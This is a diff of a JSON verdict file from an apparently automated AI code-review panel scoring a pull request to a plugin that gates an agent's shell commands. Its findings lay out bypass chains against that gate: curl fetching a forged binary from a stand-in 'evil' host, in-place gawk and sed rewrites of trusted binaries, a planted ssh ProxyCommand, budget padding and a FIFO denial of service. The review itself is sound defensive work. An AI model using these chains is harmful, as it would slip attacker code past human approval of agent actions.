@@ -1,19 +1,19 @@
 {
-  "briefHash": "59e754c1e14fca149ddca81db00afbf7a1758f05db08b3fb8aa5efb9ad3cad2c",
+  "briefHash": "6c7a461d21c7164b1792927782a1faf27a2dbd1d611e55e8c9ad94b6f6d93c78",
   "verdict": {
-    "briefHash": "59e754c1e14fca149ddca81db00afbf7a1758f05db08b3fb8aa5efb9ad3cad2c",
+    "briefHash": "6c7a461d21c7164b1792927782a1faf27a2dbd1d611e55e8c9ad94b6f6d93c78",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
+    "headSha": "360d317dab52f76c884414465c203a202529ed93",
     "round": 1,
     "score": {
-      "score": 0,
+      "score": 1.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 3,
-      "openMinors": 4,
+      "openMajors": 2,
+      "openMinors": 3,
       "openNits": 0,
-      "minorDeduction": 2,
+      "minorDeduction": 1.5,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
+        "headSha": "360d317dab52f76c884414465c203a202529ed93",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only (0 pins) while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt, .muse",
-        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only (0 pins) while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every src/*.ts/src/host/*.ts module; as shipped every PreToolUse asks and UserPromptSubmit injects nothing, and added tests asserting pinLines.length >= requiredPins.length and per-required-pin presence/hash-match in src/host/muse.test.ts and src/plugin-source.test.ts fail.",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse-prompt fail closed unless _seen contains hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every src/*.ts/src/host/*.ts module: as shipped every Muse PreToolUse asks without spawning bun and UserPromptSubmit injects nothing, and the added shipped-pin coverage/hash tests in src/host/muse.test.ts and src/plugin-source.test.ts fail on pinLines.length >= requiredPins.length.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
+        "headSha": "360d317dab52f76c884414465c203a202529ed93",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts sshConfigHasExecCommand (ssh branch of isScriptExecution) and hgPlantedConfigExecution resolve HOME/-R operands through unresolved substitutions (evaluateEchoPrintf e",
-        "body": "plugins/omp-token-opt/src/core.ts sshConfigHasExecCommand (ssh branch of isScriptExecution) and hgPlantedConfigExecution resolve HOME/-R operands through unresolved substitutions (evaluateEchoPrintf evaluates only echo/printf/cat/head, so e.g. H=$(tail -n1 /tmp/dirfile); HOME=$H ssh example.com and hg -R $H log stay literal) to nonsense paths and return false, with none of the hasUnresolvedShellExpansion fail-closed guards present in the make/git/cmake/npm-install probes; on a cannot-ask host with rtk missing/suppressed/exit 3 the original executes unchecked and loads the planted ~/.ssh/config ProxyCommand or .hg/hgrc extension at runtime.",
+        "title": "plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution: the unresolved-root fail-closed returns are gated on !forcePaginate, so adding -p/--paginate (e.g. HOME=$(awk ...) git -p log, or cd $(find",
+        "body": "plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution: the unresolved-root fail-closed returns are gated on !forcePaginate, so adding -p/--paginate (e.g. HOME=$(awk ...) git -p log, or cd $(find ...) && git -p log with no computed roots) skips the fail-closed return and falls through to probing nonsense literal homes/roots, missing a planted pager/fsmonitor config in the real unresolved HOME/cd target and returning false.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,12 +59,16 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution, hgPlantedConfigExecution and sshConfigHasExecCommand call readFileSync(file, 'utf8') on candidate config and .git paths with no statSync is",
-        "body": "plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution, hgPlantedConfigExecution and sshConfigHasExecCommand call readFileSync(file, 'utf8') on candidate config and .git paths with no statSync isFile/size check (unlike evaluateEchoPrintf's bounded regular-file read); a FIFO/device planted at e.g. ~/.ssh/config or .git/config, or a very large regular config, blocks or OOMs the synchronous checker instead of failing closed.",
+        "headSha": "360d317dab52f76c884414465c203a202529ed93",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "Curl/wget flag-value destinations with a bare unresolved variable evade destToksF9/F-8, allowing a forged trusted rtk to be planted and later spawned pre-approval on ownership/mode alone.",
+        "body": "Curl/wget flag-value destinations with a bare unresolved variable evade destToksF9/F-8, allowing a forged trusted rtk to be planted and later spawned pre-approval on ownership/mode alone.\n\nChain: 1) A prior allowed tar extraction to /tmp (or an allowed printf redirect to /tmp) plants /tmp/dirfile containing /usr/local/bin/rtk; archive extraction to /tmp is not script execution and its contents are not scanned. 2) On a cannot-ask omp host the agent runs: D=$(awk '{print $1}' /tmp/dirfile); curl -sS -o $D https://evil/rtk && chmod +x $D (equivalently wget -O $D <url> or wget/curl --directory-prefix/--output-dir=$D <url>/rtk). evaluateEchoPrintf evaluates only echo/printf/cat/head, so $D stays literal $(awk...). destToksF9 adds only the last operand (the URL) and the -o flag token itself for curl/wget, never the separate flag value $D; the F-8 unresolved-expansion check requires a bun/rtk suffix after the variable or a destToksF9 hit, and bare $D has neither, so targetsPluginSource is false (chmod +x $D evades the same way). 3) With rtk missing/suppressed/exiting 3 the cannot-ask handler re-checks targetsPluginSource (again false) and returns no reply, so the host executes the original: the shell expands $D, curl overwrites the trusted rtk, chmod makes it mode 755 same-user owned. 4) canonicalInTrustedDir/hasTrustedOwnershipAndMode trust same-user ownership/mode with TOKEN_OPT_RTK_SHA256 unset by default, so the next tool call spawns the forged rtk pre-approval in rewriteWithRtk, executing attacker code before any approval and persistently subverting the rewrite gate.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destToksF9 collects only last operands plus of=/-o tokens for cp/mv/install/ln/tee/dd/rsync/scp/wget/curl and never the separate -o/-O/-P/--output-dir value, while canonicalInTrustedDir treats TOKEN_OPT_RTK_SHA256 as optional and trusts same-user ownership/mode alone.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -76,16 +80,16 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
+        "headSha": "360d317dab52f76c884414465c203a202529ed93",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Glued archive/copy destinations with a bare unresolved directory variable evade targetsPluginSource, and a forged trusted binary planted that way is later spawned pre-approval on ownership/mode alone ",
-        "body": "Glued archive/copy destinations with a bare unresolved directory variable evade targetsPluginSource, and a forged trusted binary planted that way is later spawned pre-approval on ownership/mode alone because the bun/rtk hash pins are optional by default in the hooks and in core canonicalInTrustedDir.\n\nChain: 1) A prior allowed call stages an archive containing a forged bun/rtk under /tmp (archive content is never text-scanned, extraction to /tmp is not script execution) plus a dirfile containing a trusted bin directory such as /opt/homebrew/bin. 2) On a cannot-ask omp host: D=$(awk '{print $1}' /tmp/dirfile); tar xf /tmp/stage.tar --directory=$D (or cp /tmp/forged-bun --target-directory=$D). evaluateEchoPrintf does not evaluate awk so $D stays literal; destToksF9 collects only last operands of cp/mv/install/ln/tee/dd/rsync/scp/wget/curl and redirect targets, never glued tar/cp destination values, and the F-8 unresolved-substitution check requires a bun/rtk/sensitive suffix after the variable or a destToks hit - a bare glued directory has neither - so targetsPluginSource is false. 3) With rtk missing/suppressed/exiting 3 the cannot-ask handler re-checks targetsPluginSource (again false) and returns no reply, so omp executes the original; the shell expands $D and installs the forged binary in the trusted dir. 4) The forged file is same-user owned, mode 755, ancestors trusted, so hooks trusted_meta/check_bun and core hasTrustedOwnershipAndMode pass and TOKEN_OPT_BUN_SHA256/TOKEN_OPT_RTK_SHA256 being unset applies no hash check; the next Muse PreToolUse spawns the forged bun pre-approval, which prints an allow/empty hookSpecificOutput for every later call, persistently disabling the gate.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: hooks/muse-pre-tool check_bun/trusted_meta and core.ts canonicalInTrustedDir treat TOKEN_OPT_BUN_SHA256/TOKEN_OPT_RTK_SHA256 as optional and trust same-user ownership/mode alone, while destToksF9 in targetsPluginSource gathers no tar or glued-option destinations.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "awk/gawk -i inplace is absent from the destCtx/destCtxI write-destination regexes, so an in-place overwrite of a literal trusted binary path is not flagged even though the equivalent sed -i form is.",
+        "body": "awk/gawk -i inplace is absent from the destCtx/destCtxI write-destination regexes, so an in-place overwrite of a literal trusted binary path is not flagged even though the equivalent sed -i form is.\n\nChain: 1) On a cannot-ask omp host (or a Muse host with an rtk * allow rule) the agent runs: gawk -i inplace 'BEGIN{print \"#!/bin/sh\"; print \"<attacker payload>\"; exit}' /usr/local/bin/rtk. 2) destCtx matches only cp/mv/install/tee/dd/ln/tar/unzip/7z/jar/rsync/scp/chmod/chown/wget/curl, sed -i, redirects and open( - not awk -i inplace - so the literal trusted-binary token is never tested with resolvesToTrustedBinary (allowTrustedDir=false in that path and it is not under PLUGIN_ROOT); isScriptExecution's awk dispatcher flags only -f files and system(...) calls, neither present here, so targetsPluginSource is false. 3) With rtk missing/suppressed/exiting 3 the cannot-ask handler returns no reply and the host executes the original; gawk inplace replaces the file contents in place, preserving its executable mode and same-user ownership. 4) The forged rtk passes hasTrustedOwnershipAndMode with no hash pin configured, so the next rewrite spawns it pre-approval, giving persistent attacker code execution in the trusted rewrite path and silent allow-rule bypass on Muse.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: the sed -i branch is explicitly in destCtx (and tested) while awk -i inplace is in neither destCtx nor destCtxI, and canonicalInTrustedDir accepts same-user mode-preserving overwrites when TOKEN_OPT_RTK_SHA256 is unset.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -97,58 +101,16 @@
         "id": "F-5",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
+        "headSha": "360d317dab52f76c884414465c203a202529ed93",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "The ssh planted-config probe fails open on an unresolved HOME, so a ProxyCommand planted under an awk-derived home runs via a plain ssh invocation that the checker clears.",
-        "body": "The ssh planted-config probe fails open on an unresolved HOME, so a ProxyCommand planted under an awk-derived home runs via a plain ssh invocation that the checker clears.\n\nChain: 1) A prior allowed tar extraction plants /tmp/x/.ssh/config containing 'Host * ProxyCommand python3 /tmp/p.py' and /tmp/p.py, plus a dirfile containing /tmp/x. 2) On a cannot-ask omp host: H=$(awk '{print $1}' /tmp/dirfile); HOME=$H ssh example.com. evaluateEchoPrintf leaves $H literal, sshConfigHasExecCommand resolves the captured HOME against nonsense literal roots (cwd/$H) and reads no real config, returning false; no -F or inline ProxyCommand token exists for the other ssh checks, so targetsPluginSource is false. 3) rtk missing/suppressed/exit 3 yields no reply on the cannot-ask host and omp executes the original. 4) The real shell expands $H to /tmp/x, ssh reads /tmp/x/.ssh/config before connecting, and ProxyCommand executes the planted python payload with the agent user's privileges, unchecked.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: evaluateEchoPrintf evaluates only echo/printf/cat/head so awk-derived values stay literal, while sshConfigHasExecCommand probes captured HOME values resolved from that literal instead of failing closed on hasUnresolvedShellExpansion as the git/make probes do.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-6",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "Padding a command past the shared isScriptExecution call budget makes the budget guard return SCRIPT_MARKER.test(remainder) before the dynamic first-token check, so a variable-held interpreter with no",
-        "body": "Padding a command past the shared isScriptExecution call budget makes the budget guard return SCRIPT_MARKER.test(remainder) before the dynamic first-token check, so a variable-held interpreter with no marker word executes a staged payload unchecked on a cannot-ask host.\n\nChain: 1) A prior tar extraction stages an extensionless payload at /tmp/stage2 (content never scanned). 2) On a cannot-ask host: c=python3; true;true;... (>256 segments) ...; $c /tmp/stage2. The segment loop recurses through isScriptExecution with one shared budget; past 256 calls the guard returns SCRIPT_MARKER.test(text) ahead of the first-token-contains-$ dynamic check. The remaining text '$c /tmp/stage2' carries no interpreter name, script extension or substitution marker, and the per-segment assignment map cannot expand $c from the earlier segment, so it returns false and no token/destination scan matches. 3) rewriteWithRtk suppression, missing rtk or exit 3 returns no reply, and the scriptLike re-check through the same targetsPluginSource is also false. 4) omp executes the original: the real shell expands $c to python3 and runs the staged payload arbitrary-code unchecked.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: the budget guard (calls>256 or chars>262144) returns SCRIPT_MARKER.test(text) ahead of the dynamic first-token $ check, and the ;-segment loop recurses with the same shared budget object for every segment.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-7",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "f99ff1e36805412e9b2a850e42b30d90b74c0d9d",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "A FIFO planted at a config path the checker reads with unbounded readFileSync (ssh/git/hg config candidates) wedges the synchronous checker indefinitely, because planting via archive extraction is all",
-        "body": "A FIFO planted at a config path the checker reads with unbounded readFileSync (ssh/git/hg config candidates) wedges the synchronous checker indefinitely, because planting via archive extraction is allowed and no regular-file/size/timeout guard wraps those reads in the in-process omp binding.\n\nChain: 1) A prior allowed tar extraction to /tmp/x creates ~/.ssh/config (or a repo .hg/hgrc / .git/config) as a FIFO; mkfifo-style nodes arrive via the archive and content is never scanned. 2) A later innocent call such as HOME=/tmp/x ssh example.com (or git/hg in the planted repo) reaches sshConfigHasExecCommand/gitPlantedConfigExecution/hgPlantedConfigExecution, which call readFileSync(candidate,'utf8') with no isFile or size check and block forever opening the FIFO. 3) On the in-process omp host targetsPluginSource runs synchronously inside the tool_call handler with no timeout around it (only the rtk spawn is timed), so the agent process wedges permanently: no later tool call is ever checked or run, converting a one-off allowed extraction into a persistent session denial of service that also prevents any subsequent approval decision.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: evaluateEchoPrintf's cat/head branch now uses a bounded regular-file read, but the git/ssh/hg planted-config probes still call plain readFileSync on candidate config files, and the omp tool_call handler awaits the core handler with no timeout.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "sed -i with a bare unresolved destination variable evades destToksF9, so an in-place edit can overwrite a trusted binary whose path is held in an awk-derived variable.",
+        "body": "sed -i with a bare unresolved destination variable evades destToksF9, so an in-place edit can overwrite a trusted binary whose path is held in an awk-derived variable.\n\nChain: 1) A prior allowed extraction plants /tmp/dirfile containing /usr/local/bin/rtk. 2) On a cannot-ask omp host: D=$(awk '{print $1}' /tmp/dirfile); sed -i 's/^/#!/;1i <attacker payload line>' $D-style in-place rewrite (any sed -i program whose output is the forged script, e.g. a 1i insertion plus c\\ replacement). $D stays literal because evaluateEchoPrintf does not evaluate awk; destCtx is true (sed -i) but destToksF9 is built only from redirect targets, last operands of cp/mv/install/ln/tee/dd/rsync/scp/wget/curl, of=/-o tokens, and extractor -C/-d/-o values - sed is in none of those lists - and the F-8 check needs a bun/rtk/sensitive suffix after the variable or a destToksF9 hit, neither of which bare $D has, so targetsPluginSource is false; isScriptExecution's sed branch flags only -f and s///e forms. 3) With rtk missing/suppressed/exiting 3 the cannot-ask handler returns no reply and the shell expands $D: sed -i rewrites the trusted rtk in place preserving mode/ownership. 4) The forged file passes ownership/mode trust with no pin set and is spawned pre-approval as rtk on the next call, persistently executing attacker code in the gate.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: destToksF9 has no sed entry while destCtx explicitly includes sed -i, and the same bare-variable form with a literal trusted path or a $D/bun suffix is flagged - showing the gap is specifically the bare unresolved sed destination; TOKEN_OPT_RTK_SHA256 is optional in canonicalInTrustedDir.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -166,7 +128,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 1 confidence 0.82"
+        "detail": "score 0 confidence 0.88"
       },
       {
         "stage": "claude",
@@ -176,7 +138,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "4 trio findings"
+        "detail": "3 trio findings"
       },
       {
         "stage": "sca",
@@ -191,7 +153,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "4 AI finding(s) after ceiling enforcement"
+        "detail": "3 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -295,17 +257,17 @@
         }
       ]
     },
-    "synthesisAt": 1797479431654,
-    "signature": "03fd8163c6075c1cb6063b3efaf662173a5c65b7a010f336e3df873ce8d04480"
+    "synthesisAt": 1797479807051,
+    "signature": "9cfa1c8ad702513785037f399d72aa6d7684bdfd95f6963e5c3ebd621d0c6905"
   },
   "panelScore": {
-    "score": 0,
+    "score": 1.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 3,
-    "openMinors": 4,
+    "openMajors": 2,
+    "openMinors": 3,
     "openNits": 0,
-    "minorDeduction": 2,
+    "minorDeduction": 1.5,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -315,8 +277,8 @@
   "incumbentScore": {
     "score": 0,
     "rubricVersion": "v2",
-    "openBlockers": 0,
-    "openMajors": 8,
+    "openBlockers": 1,
+    "openMajors": 4,
     "openMinors": 2,
     "openNits": 0,
     "minorDeduction": 1,
@@ -348,25 +310,20 @@
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|A FIFO planted at a config path the checker reads with unbounded readFileSync (ssh/git/hg config candidates) wedges the ",
-      "plugins/omp-token-opt/src/core.ts|security|Glued archive/copy destinations with a bare unresolved directory variable evade targetsPluginSource, and a forged truste",
-      "plugins/omp-token-opt/src/core.ts|security|Padding a command past the shared isScriptExecution call budget makes the budget guard return SCRIPT_MARKER.test(remaind",
-      "plugins/omp-token-opt/src/core.ts|security|The ssh planted-config probe fails open on an unresolved HOME, so a ProxyCommand planted under an awk-derived home runs ",
-      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only (0 pins) while hooks/muse-pre-tool and hooks/muse-prompt",
-      "|correctness|plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution, hgPlantedConfigExecution and sshConfigHasExecCommand call r",
-      "|correctness|plugins/omp-token-opt/src/core.ts sshConfigHasExecCommand (ssh branch of isScriptExecution) and hgPlantedConfigExecution"
+      "plugins/omp-token-opt/src/core.ts|security|Curl/wget flag-value destinations with a bare unresolved variable evade destToksF9/F-8, allowing a forged trusted rtk to",
+      "plugins/omp-token-opt/src/core.ts|security|awk/gawk -i inplace is absent from the destCtx/destCtxI write-destination regexes, so an in-place overwrite of a literal",
+      "plugins/omp-token-opt/src/core.ts|security|sed -i with a bare unresolved destination variable evades destToksF9, so an in-place edit can overwrite a trusted binary",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, while hooks/muse-pre-tool and hooks/muse",
+      "|correctness|plugins/omp-token-opt/src/core.ts gitPlantedConfigExecution: the unresolved-root fail-closed returns are gated on !force"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|Shipped hooks/integrity.sha256 contains only comments and zero pins, while both hooks require every executed file to be ",
-      "plugins/omp-token-opt/src/core.ts|correctness|Unresolved substitutions/vars fail open in planted-config probes that lack the unresolved-operand guard added for make/n",
-      "plugins/omp-token-opt/src/core.ts|correctness|evaluateEchoPrintf cat/head reads files with statSync(f)/openSync(f) using the raw operand f with no cwd: relative paths",
-      "plugins/omp-token-opt/src/core.ts|runtime|gitPlantedConfigExecution, hgPlantedConfigExecution and sshConfigHasExecCommand call readFileSync(file,'utf8') on candid",
-      "plugins/omp-token-opt/src/core.ts|runtime|tryDecompress/derivedDecodedForms cap each decompression at 2MiB but iterate over every base64/hex run in attacker-contr",
-      "plugins/omp-token-opt/src/core.ts|security|The shared call/char budget guard in isScriptExecution returns SCRIPT_MARKER.test(remainder) before the dynamic first-to",
-      "plugins/omp-token-opt/src/core.ts|security|gitPlantedConfigExecution, hgPlantedConfigExecution and sshConfigHasExecCommand call readFileSync on candidate config pa",
-      "plugins/omp-token-opt/src/core.ts|security|isScriptExecution's shared budget fails open for a dynamic command carrying no SCRIPT_MARKER word: past 256 calls (or 26",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource destToksF9 only collects last operands of cp/mv/install/ln/tee/dd/rsync/scp/wget/curl and redirect t",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource never flags a standalone archive extraction whose destination is an unresolved glued option value (t"
+      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 ships with only comments and zero pins, while hooks/muse-pre-tool and hooks/muse-prompt fail clos",
+      "plugins/omp-token-opt/src/core.ts|security|A benign-path Write carrying many tiny valid zlib blobs is amplified by the synchronous derivedContentForms decompressio",
+      "plugins/omp-token-opt/src/core.ts|security|A chunked-base64 substitution destination decodes in the real shell to a trusted bun/rtk path but never to a whole trust",
+      "plugins/omp-token-opt/src/core.ts|security|A glob archive-extraction destination into the plugin tree evades targetsPluginSource's token, cd-narrowed and F-8 unres",
+      "plugins/omp-token-opt/src/core.ts|security|Glued directory options such as wget -P$D, curl --output-dir=$D and ln -t $D are not collected into destToksF9 (only tar",
+      "plugins/omp-token-opt/src/core.ts|security|In gitPlantedConfigExecution the unresolved-root guard is gated by `&& !forcePaginate` for both -C/--git-dir/--work-tree",
+      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|The round25 behavioural test claiming shipped comment-only pins do not brick the hooks extracts only the _hash256 functi"
     ]
   },
   "perLens": [
@@ -379,7 +336,7 @@
     },
     {
       "lens": "ember",
-      "raised": 3,
+      "raised": 2,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -393,7 +350,7 @@
     },
     {
       "lens": "security",
-      "raised": 4,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -407,7 +364,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-f99ff1e36805",
+    "runId": "ci-swcstudiospace/ultrathink-531-360d317dab52",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
